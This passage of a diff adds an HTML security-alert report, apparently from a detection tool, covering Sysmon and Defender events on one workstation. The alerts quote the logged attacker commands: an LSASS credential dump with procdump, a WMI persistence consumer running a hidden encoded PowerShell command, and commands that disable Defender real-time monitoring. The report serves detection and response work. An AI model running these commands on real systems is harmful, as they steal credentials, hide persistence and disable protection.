+            &quot;#text&quot;: &quot;0x1fffff&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CallTrace&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|C:\\Windows\\System32\\KERNELBASE.dll+2c1ae&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SourceUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUser&quot;,
+            &quot;#text&quot;: &quot;NT AUTHORITY\\SYSTEM&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert critical">
+  <div class="head">
+    <span class="chip critical">Critical</span>
+    <span class="rule-id">ALT-0004 · WH-005</span>
+    <h3>Known credential dumping tool</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:31:06 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></div></div>
+  </div>
+  <p class="desc">The command line names a credential dumping tool or the built-in dump trick that copies LSASS through comsvcs.dll. Assume every credential that was cached on the host is compromised.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1003/001/">https://attack.mitre.org/techniques/T1003/001/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/procdump">https://learn.microsoft.com/en-us/sysinternals/downloads/procdump</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:31:06 UTC</td><td>1</td><td>procdump64.exe -accepteula -ma lsass.exe C:\Users\a.hassan\AppData\Local\Temp\lsass.dmp</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:31:06.512Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4110,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:31:06.512&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6116-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6116&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Users\\a.hassan\\AppData\\Local\\Temp\\procdump64.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Users\\a.hassan\\AppData\\Local\\Temp\\procdump64.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Users\\a.hassan\\AppData\\Local\\Temp\\procdump64.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;procdump64.exe -accepteula -ma lsass.exe C:\\Users\\a.hassan\\AppData\\Local\\Temp\\lsass.dmp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6117-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6117&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c procdump64 -accepteula -ma lsass.exe %TEMP%\\lsass.dmp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0005 · WH-009</span>
+    <h3>WMI event subscription created</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:55:02 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></div></div>
+  </div>
+  <p class="desc">A permanent WMI event filter, consumer or binding was registered. The subscription lives in the WMI repository, survives reboots and leaves no service or scheduled task behind, which is why it is a favourite for fileless persistence.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1546/003/">https://attack.mitre.org/techniques/T1546/003/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon">https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>EventType</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:55:02 UTC</td><td>21</td><td>WmiBinding</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 21,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:55:02.557Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4136,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventType&quot;,
+            &quot;#text&quot;: &quot;WmiBinding&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:55:02.557&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Operation&quot;,
+            &quot;#text&quot;: &quot;Created&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Consumer&quot;,
+            &quot;#text&quot;: &quot;CommandLineEventConsumer.Name=\&quot;Updater\&quot;&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Filter&quot;,
+            &quot;#text&quot;: &quot;EventFilter.Name=\&quot;Updater\&quot;&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0006 · WH-009</span>
+    <h3>WMI event subscription created</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:55:01 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></div></div>
+  </div>
+  <p class="desc">A permanent WMI event filter, consumer or binding was registered. The subscription lives in the WMI repository, survives reboots and leaves no service or scheduled task behind, which is why it is a favourite for fileless persistence.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1546/003/">https://attack.mitre.org/techniques/T1546/003/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon">https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>EventType</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:55:01 UTC</td><td>20</td><td>WmiConsumer</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 20,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:55:01.004Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4135,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventType&quot;,
+            &quot;#text&quot;: &quot;WmiConsumer&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:55:01.004&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Operation&quot;,
+            &quot;#text&quot;: &quot;Created&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Name&quot;,
+            &quot;#text&quot;: &quot;Updater&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Type&quot;,
+            &quot;#text&quot;: &quot;Command Line&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Destination&quot;,
+            &quot;#text&quot;: &quot;powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0007 · WH-009</span>
+    <h3>WMI event subscription created</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:55:00 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></div></div>
+  </div>
+  <p class="desc">A permanent WMI event filter, consumer or binding was registered. The subscription lives in the WMI repository, survives reboots and leaves no service or scheduled task behind, which is why it is a favourite for fileless persistence.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1546/003/">https://attack.mitre.org/techniques/T1546/003/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon">https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>EventType</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:55:00 UTC</td><td>19</td><td>WmiFilter</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 19,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:55:00.118Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4134,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventType&quot;,
+            &quot;#text&quot;: &quot;WmiFilter&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:55:00.118&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Operation&quot;,
+            &quot;#text&quot;: &quot;Created&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventNamespace&quot;,
+            &quot;#text&quot;: &quot;root\\cimv2&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Name&quot;,
+            &quot;#text&quot;: &quot;Updater&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Query&quot;,
+            &quot;#text&quot;: &quot;SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA &#x27;Win32_PerfFormattedData_PerfOS_System&#x27;&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0008 · WH-011</span>
+    <h3>Windows Defender protection disabled</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:53:40 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></div></div>
+  </div>
+  <p class="desc">Real-time protection was reported as disabled, the Defender registry value was set to zero, or PowerShell was used to turn off a protection feature or add an exclusion. This is usually the first thing malware does after execution.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1562/001/">https://attack.mitre.org/techniques/T1562/001/</a></li><li><a href="https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference">https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetObject</th><th>Details</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:53:40 UTC</td><td>1</td><td></td><td></td><td>powershell.exe -Command Set-MpPreference -DisableRealtimeMonitoring $true</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:53:40.227Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4131,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:53:40.227&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6124-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6124&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;powershell.exe -Command Set-MpPreference -DisableRealtimeMonitoring $true&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6125-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6125&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c powershell -Command Set-MpPreference -DisableRealtimeMonitoring $true&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0009 · WH-011</span>
+    <h3>Windows Defender protection disabled</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:53:02 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></div></div>
+  </div>
+  <p class="desc">Real-time protection was reported as disabled, the Defender registry value was set to zero, or PowerShell was used to turn off a protection feature or add an exclusion. This is usually the first thing malware does after execution.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1562/001/">https://attack.mitre.org/techniques/T1562/001/</a></li><li><a href="https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference">https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetObject</th><th>Details</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:53:02 UTC</td><td>13</td><td>HKLM\SOFTWARE\Microsoft\Windows Defender\Real-Time Protection\DisableRealtimeMonitoring</td><td>DWORD (0x00000000)</td><td></td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 13,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:53:02.441Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4130,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventType&quot;,
+            &quot;#text&quot;: &quot;SetValue&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:53:02.441&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6101&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetObject&quot;,
+            &quot;#text&quot;: &quot;HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Details&quot;,
+            &quot;#text&quot;: &quot;DWORD (0x00000000)&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0010 · WH-011</span>
+    <h3>Windows Defender protection disabled</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:52:11 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">-</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></div></div>
+  </div>
+  <p class="desc">Real-time protection was reported as disabled, the Defender registry value was set to zero, or PowerShell was used to turn off a protection feature or add an exclusion. This is usually the first thing malware does after execution.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1562/001/">https://attack.mitre.org/techniques/T1562/001/</a></li><li><a href="https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference">https://learn.microsoft.com/en-us/powershell/module/defender/set-mppreference</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetObject</th><th>Details</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:52:11 UTC</td><td>5001</td><td></td><td></td><td></td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Windows Defender&quot;,
+          &quot;@Guid&quot;: &quot;{11cd958a-c507-4ef3-b3f2-5fd9dfbd42b9}&quot;
+        },
+        &quot;EventID&quot;: 5001,
+        &quot;Version&quot;: 0,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 0,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:52:11.660Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4129,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Windows Defender/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;Product Name&quot;,
+            &quot;#text&quot;: &quot;Microsoft Defender Antivirus&quot;
